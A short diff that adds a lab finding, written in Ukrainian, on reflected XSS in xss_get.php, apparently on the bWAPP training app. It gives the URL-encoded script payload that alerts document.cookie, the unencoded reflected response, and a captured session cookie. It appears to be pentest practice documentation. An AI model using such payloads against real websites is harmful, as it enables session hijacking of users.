@@ -1,0 +1,7 @@
+# V1 — Reflected XSS (GET) — xss_get.php
+Cookie: security_level=0; PHPSESSID=<сесія bee>
+Запит: GET /xss_get.php?firstname=%3Cscript%3Ealert%28%27V1+%27%2Bdocument.cookie%29%3C%2Fscript%3E&lastname=x&form=submit
+HTTP 200
+Фрагмент відповіді: " name="form" value="submit">Go</button> </form> <br /> Welcome <script>alert('V1 '+document.cookie)</script> x </div> <div id="side"> <a href=
+Payload у відповіді без кодування: ТАК
+alert() у браузері: ТАК — V1 PHPSESSID=a1st3ottcl3jnjh6cn736oo3e2; security_level=0
